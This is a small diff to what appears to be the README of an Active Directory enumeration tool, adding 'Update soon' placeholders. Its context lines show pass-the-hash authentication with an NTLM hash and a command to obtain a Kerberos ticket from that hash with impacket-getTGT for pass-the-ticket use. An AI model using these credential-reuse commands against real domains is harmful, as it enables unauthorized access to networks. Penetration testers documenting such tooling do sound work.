@@ -43,16 +43,16 @@ powerview domain.local/user -H "b38ff50264b74508085d82c69794a4d8" --dc-ip 10.10.
 - `--aes-key` 
 
 ```
-
+Update soon
 ```
 
 - `-k @ --kerberos` (Kerberos @ Pass the ccache)
 
-```
+```cs
 # Steps to get .ccache
 impacket-getTGT -dc-ip 10.10.10.10 -hashes ":b38ff50264b74508085d82c69794a4d8" domain.local/user
 export KRB5CCNAME=user.ccache
 
 # Commands
-
+Update soon
 ```
